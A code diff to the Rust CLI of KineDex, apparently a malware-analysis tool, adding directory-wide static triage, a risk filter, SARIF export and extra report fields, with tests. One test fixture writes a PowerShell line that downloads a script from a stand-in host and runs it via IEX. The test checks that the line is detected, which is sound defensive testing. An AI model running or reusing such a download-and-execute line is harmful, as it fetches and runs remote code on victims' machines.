@@ -1,7 +1,7 @@
 use anyhow::{Context, Result};
 use clap::{Parser, Subcommand, ValueEnum};
 use kinedex_analyzer::{
-    AnalysisReport, Severity, StaticTriageSummary, render_all_soc_artifacts,
+    AnalysisReport, ExtractedIocs, Severity, StaticTriageSummary, render_all_soc_artifacts,
     render_attack_navigator_layer, render_defanged_iocs, render_iocs_json, render_markdown_summary,
     render_misp_event, render_sarif_report, render_sigma_rule, render_stix_bundle,
     render_yara_rule,
@@ -133,11 +133,18 @@ enum Commands {
         #[arg(long = "arg")]
         args: Vec<String>,
     },
-    /// Host-safe instant static PE, mitigations, capability & signature triage (zero VM execution)
+    /// Host-safe instant static PE, mitigations, capability & signature triage (file or directory, zero VM execution)
     Triage {
-        sample: PathBuf,
+        /// Sample file or directory to inspect statically
+        target: PathBuf,
         #[arg(long)]
         json: bool,
+        /// Minimum static risk score filter (0..=100)
+        #[arg(long, default_value_t = 0)]
+        min_risk: u8,
+        /// Optional output file path for OASIS SARIF v2.1.0 static findings
+        #[arg(long)]
+        sarif: Option<PathBuf>,
     },
     /// Probe hypervisors, sibling Dex ecosystem tools, and optional live VM prerequisites
     Doctor {
@@ -414,16 +421,65 @@ async fn main() -> Result<()> {
                 );
             }
         }
-        Commands::Triage { sample, json } => {
-            let summary = run_triage_file(&sample)?;
-            if json {
+        Commands::Triage {
+            target,
+            json,
+            min_risk,
+            sarif,
+        } => {
+            let is_dir = target.is_dir();
+            let summaries = run_triage_target(&target)?;
+            let filtered: Vec<&StaticTriageSummary> = summaries
+                .iter()
+                .filter(|s| s.risk_score >= min_risk)
+                .collect();
+            if let Some(sarif_path) = sarif {
+                if let Some(parent) = sarif_path.parent()
+                    && !parent.as_os_str().is_empty()
+                {
+                    std::fs::create_dir_all(parent).with_context(|| {
+                        format!("failed to create directory {}", parent.display())
+                    })?;
+                }
+                std::fs::write(&sarif_path, render_triage_sarif(&filtered))
+                    .with_context(|| format!("failed to write {}", sarif_path.display()))?;
+                if !json {
+                    println!("SARIF EXPORTED: {}", sarif_path.display());
+                }
+            }
+            if !is_dir {
+                if json {
+                    if let Some(single) = filtered.first() {
+                        println!(
+                            "{}",
+                            serde_json::to_string_pretty(single)
+                                .context("failed to serialize static triage JSON")?
+                        );
+                    } else {
+                        println!("null");
+                    }
+                } else if let Some(single) = filtered.first() {
+                    print_triage_summary(single);
+                } else {
+                    println!(
+                        "(min_risk={min_risk} filtresi altında kaldı: {} ({}/100))",
+                        summaries[0].sample_name, summaries[0].risk_score
+                    );
+                }
+            } else if json {
+                let doc = serde_json::json!({
+                    "totalScanned": summaries.len(),
+                    "matched": filtered.len(),
+                    "minRisk": min_risk,
+                    "results": filtered,
+                });
                 println!(
                     "{}",
-                    serde_json::to_string_pretty(&summary)
-                        .context("failed to serialize static triage JSON")?
+                    serde_json::to_string_pretty(&doc)
+                        .context("failed to serialize directory static triage JSON")?
                 );
             } else {
-                print_triage_summary(&summary);
+                print_triage_table(summaries.len(), min_risk, &filtered);
             }
         }
         Commands::Doctor {
@@ -708,6 +764,157 @@ fn load_report_and_dir(path: &Path) -> Result<(AnalysisReport, PathBuf)> {
     Ok((report, dir))
 }
 
+fn run_triage_target(target: &Path) -> Result<Vec<StaticTriageSummary>> {
+    if target.is_dir() {
+        let mut files = Vec::new();
+        for entry in std::fs::read_dir(target)
+            .with_context(|| format!("failed to read directory {}", target.display()))?
+        {
+            let child = entry?.path();
+            if child.is_file() {
+                files.push(child);
+            }
+        }
+        files.sort();
+        if files.is_empty() {
+            anyhow::bail!("no sample files found in directory {}", target.display());
+        }
+        let mut summaries = Vec::with_capacity(files.len());
+        for file in files {
+            summaries.push(run_triage_file(&file)?);
+        }
+        Ok(summaries)
+    } else if target.is_file() {
+        Ok(vec![run_triage_file(target)?])
+    } else {
+        anyhow::bail!("triage target does not exist: {}", target.display());
+    }
+}
+
+fn triage_summary_to_report(summary: &StaticTriageSummary) -> AnalysisReport {
+    AnalysisReport {
+        case_id: summary.sample_name.clone(),
+        sample_sha256: summary.sample_sha256.clone(),
+        sample_size_bytes: summary.sample_size_bytes,
+        risk_score: summary.risk_score,
+        verdict: summary.verdict.clone(),
+        static_pe: Some(summary.pe.clone()),
+        findings: summary.findings.clone(),
+        iocs: ExtractedIocs::default(),
+        total_events: 0,
+        suite_correlation: None,
+        screenshots: Vec::new(),
+        decoded_commands: summary.decoded_commands.clone(),
+        quarantined_artifacts: Vec::new(),
+        tags: summary.tags.clone(),
+        kill_chain: summary.kill_chain.clone(),
+        score_breakdown: summary.score_breakdown.clone(),
+        console_preview: Vec::new(),
+        capabilities: summary.capabilities.clone(),
+    }
+}
+
+fn render_triage_sarif(summaries: &[&StaticTriageSummary]) -> String {
+    if summaries.len() == 1 {
+        return render_sarif_report(&triage_summary_to_report(summaries[0]));
+    }
+    let mut seen_rule_ids = BTreeSet::new();
+    let mut merged_rules = Vec::new();
+    let mut merged_results = Vec::new();
+    for summary in summaries {
+        let rep = triage_summary_to_report(summary);
+        let raw = render_sarif_report(&rep);
+        if let Ok(val) = serde_json::from_str::<serde_json::Value>(&raw)
+            && let Some(run) = val
+                .get("runs")
+                .and_then(|r| r.as_array())
+                .and_then(|a| a.first())
+        {
+            if let Some(rules) = run
+                .get("tool")
+                .and_then(|t| t.get("driver"))
+                .and_then(|d| d.get("rules"))
+                .and_then(|r| r.as_array())
+            {
+                for rule in rules {
+                    if let Some(id) = rule.get("id").and_then(|v| v.as_str())
+                        && seen_rule_ids.insert(id.to_string())
+                    {
+                        merged_rules.push(rule.clone());
+                    }
+                }
+            }
+            if let Some(results) = run.get("results").and_then(|r| r.as_array()) {
+                merged_results.extend(results.iter().cloned());
+            }
+        }
+    }
+    let payload = serde_json::json!({
+        "$schema": "https://json.schemastore.org/sarif-2.1.0.json",
+        "version": "2.1.0",
+        "runs": [{
+            "tool": {
+                "driver": {
+                    "name": "KineDex",
+                    "fullName": "KineDex Dynamic & Static Malware Analyzer",
+                    "informationUri": "https://github.com/dRafaleD/KineDex",
+                    "rules": merged_rules
+                }
+            },
+            "results": merged_results,
+            "properties": {
+                "mode": "static-triage",
+                "sampleCount": summaries.len()
+            }
+        }]
+    });
+    serde_json::to_string_pretty(&payload).unwrap_or_else(|_| "{}".to_string()) + "\n"
+}
+
+fn print_triage_table(total_scanned: usize, min_risk: u8, matches: &[&StaticTriageSummary]) {
+    println!(
+        "=== KineDex Dizin Statik Triyajı ({} / {} dosya | min_risk={}) ===",
+        matches.len(),
+        total_scanned,
+        min_risk
+    );
+    if matches.is_empty() {
+        println!("(eşleşen örnek yok)");
+        return;
+    }
+    println!(
+        "{:<30} | {:>7} | {:<9} | {:>5} | {:<18} | Capabilities",
+        "Sample", "Risk", "Arch", "D-IAT", "ImpHash"
+    );
+    println!("{}", "-".repeat(108));
+    for s in matches {
+        let arch = if s.pe.is_pe {
+            s.pe.arch.as_str()
+        } else {
+            "non-pe"
+        };
+        let imph =
+            s.pe.import_hash
+                .as_deref()
+                .map(|h| &h[..h.len().min(16)])
+                .unwrap_or("-");
+        let caps = if s.capabilities.is_empty() {
+            "-".to_string()
+        } else {
+            truncate_col(&s.capabilities.join(", "), 28)
+        };
+        println!(
+            "{:<30} | {:>3}/100 | {:<9} | {:>5} | {:<18} | {}",
+            truncate_col(&s.sample_name, 30),
+            s.risk_score,
+            arch,
+            s.pe.delay_imports.len(),
+            imph,
+            caps
+        );
+    }
+}
+
 fn run_triage_file(sample: &Path) -> Result<StaticTriageSummary> {
     let meta = std::fs::metadata(sample)
         .with_context(|| format!("failed to inspect {}", sample.display()))?;
@@ -754,14 +961,33 @@ fn print_triage_summary(summary: &StaticTriageSummary) {
         if !pe.rwx_sections.is_empty() {
             println!("RWX Sections : {}", pe.rwx_sections.join(", "));
         }
+        if !pe.delay_imports.is_empty() {
+            let dlls: Vec<&str> = pe.delay_imports.iter().map(|d| d.dll.as_str()).collect();
+            println!(
+                "Delay-IAT    : {} DLL ({})",
+                pe.delay_imports.len(),
+                dlls.join(", ")
+            );
+        }
         if let Some(imph) = &pe.import_hash {
             println!("Import Hash  : {imph}");
         }
     } else {
         println!("Format       : non-pe (entropy={:.2})", pe.file_entropy);
     }
+    if !summary.tags.is_empty() {
+        println!("Tags         : {}", summary.tags.join(", "));
+    }
     if !summary.capabilities.is_empty() {
         println!("Capabilities : {}", summary.capabilities.join(", "));
+    }
+    if !summary.kill_chain.is_empty() {
+        let stages: Vec<String> = summary
+            .kill_chain
+            .iter()
+            .map(|k| format!("{} ({})", k.tactic, k.finding_count))
+            .collect();
+        println!("Kill-Chain   : {}", stages.join(" -> "));
     }
     if !summary.findings.is_empty() {
         println!("\n=== Statik Bulgular ({}) ===", summary.findings.len());
@@ -935,6 +1161,10 @@ fn format_run_diff(rep_a: &AnalysisReport, rep_b: &AnalysisReport) -> String {
             added_strings(&rep_a.iocs.registry_keys, &rep_b.iocs.registry_keys),
         ),
         ("New Tags in B", added_strings(&rep_a.tags, &rep_b.tags)),
+        (
+            "New Capabilities in B",
+            added_strings(&rep_a.capabilities, &rep_b.capabilities),
+        ),
         (
             "New JA3 Hashes in B",
             added_strings(&rep_a.iocs.ja3_hashes, &rep_b.iocs.ja3_hashes),
@@ -1202,7 +1432,7 @@ fn print_search_results(matches: &[AnalysisReport]) {
 #[cfg(test)]
 mod tests {
     use super::*;
-    use kinedex_analyzer::{BehavioralFinding, ExtractedIocs};
+    use kinedex_analyzer::BehavioralFinding;
 
     #[test]
     fn validates_embedded_repo_rules_directory() {
@@ -1469,12 +1699,51 @@ mod tests {
             kill_chain: Vec::new(),
             score_breakdown: Vec::new(),
             console_preview: Vec::new(),
-            capabilities: Vec::new(),
+            capabilities: vec!["Command & Control Communications".to_string()],
         };
         let diff = format_run_diff(&rep_a, &rep_b);
         assert!(diff.contains("New Tags in B: c2-network"));
+        assert!(diff.contains("New Capabilities in B: Command & Control Communications"));
         assert!(diff.contains("New JA3 Hashes in B: 4d7a28d6f2263ed61de88ca66eb011e3"));
         assert!(diff.contains("New HTTP Requests in B: POST /checkin HTTP/1.1"));
         assert!(diff.contains("New Mutexes/Pipes in B: Global\\KineDexTestMutex"));
+    }
+
+    #[test]
+    fn triage_target_directory_and_sarif_export_work() {
+        let dir =
+            std::env::temp_dir().join(format!("kinedex-cli-dir-triage-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).unwrap();
+
+        std::fs::write(dir.join("01-clean.txt"), b"hello safe text file\n").unwrap();
+        std::fs::write(
+            dir.join("02-evil.ps1"),
+            b"$c = New-Object Net.WebClient; $d = $c.DownloadString('http://evil.invalid/s.ps1'); IEX $d; powershell -enc SQBFAFgA\n",
+        )
+        .unwrap();
+
+        let all = run_triage_target(&dir).expect("dir triage");
+        assert_eq!(all.len(), 2);
+        let filtered: Vec<&StaticTriageSummary> =
+            all.iter().filter(|s| s.risk_score >= 20).collect();
+        assert_eq!(filtered.len(), 1);
+        assert_eq!(filtered[0].sample_name, "02-evil.ps1");
+
+        let sarif_str = render_triage_sarif(&filtered);
+        let sarif: serde_json::Value = serde_json::from_str(&sarif_str).expect("valid sarif json");
+        assert_eq!(sarif["version"], "2.1.0");
+        assert!(
+            sarif["runs"][0]["results"]
+                .as_array()
+                .is_some_and(|r| !r.is_empty())
+        );
+
+        let all_refs: Vec<&StaticTriageSummary> = all.iter().collect();
+        let multi_sarif: serde_json::Value =
+            serde_json::from_str(&render_triage_sarif(&all_refs)).expect("valid multi sarif");
+        assert_eq!(multi_sarif["runs"][0]["properties"]["sampleCount"], 2);
+
+        let _ = std::fs::remove_dir_all(&dir);
     }
 }
